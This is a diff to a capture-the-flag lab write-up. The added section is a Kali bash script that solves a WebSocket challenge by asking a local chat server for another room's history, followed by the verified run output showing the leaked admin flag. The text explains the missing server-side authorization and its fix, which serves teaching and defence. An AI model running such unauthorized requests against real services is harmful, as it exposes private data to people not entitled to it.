@@ -136,6 +136,45 @@ hello: {"hello": "guest", "rooms_you_can_join": ["general"]}
 
 **Why it works:** "Rooms you can join" was a UI hint, not a server-side rule. The `history` handler never checks the requester's role against the room. Fix: authorize every message against the authenticated identity bound to the connection.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s36 -->
+_File: `challenges/web/scripts/lab/solves/s36_websocket.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 36 WebSocket from a Kali terminal: websocat is the usual client (`websocat ws://host/chat`); here the
+# `websockets` package's CLI client (python3 -m websockets) does the same: one JSON message per line.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+W=ws://127.0.0.1:5006/chat
+{ echo '{"action":"help"}'; echo '{"action":"history","room":"general"}'; echo '{"action":"history","room":"admins"}'; sleep 2; } \
+  | timeout 6 python3 -m websockets $W 2>/dev/null | sed 's/^< //' | tee /tmp/wk/w36 || true
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w36 | head -1)"
+```
+<!-- END demo-kali s36 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s36 -->
+```text
+$ bash solves/s36_websocket.sh
+Connected to ws://127.0.0.1:5006/chat.
+> > 7
+[A[L< {"hello": "guest", "rooms_you_can_join": ["general"]}
+8[B> > 7
+[A[L< {"error": "unknown action", "actions": ["history", "say"]}
+8[B7
+[A[L< {"room": "general", "messages": ["welcome!"]}
+8[B7
+[A[L< {"room": "admins", "messages": ["deploy key: FLAG{websocket_messages_need_authz_too}"]}
+8[B
+[KConnection closed: 1000 (OK).
+[+] FLAG: FLAG{websocket_messages_need_authz_too}
+```
+<!-- END demo-kali-output s36 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
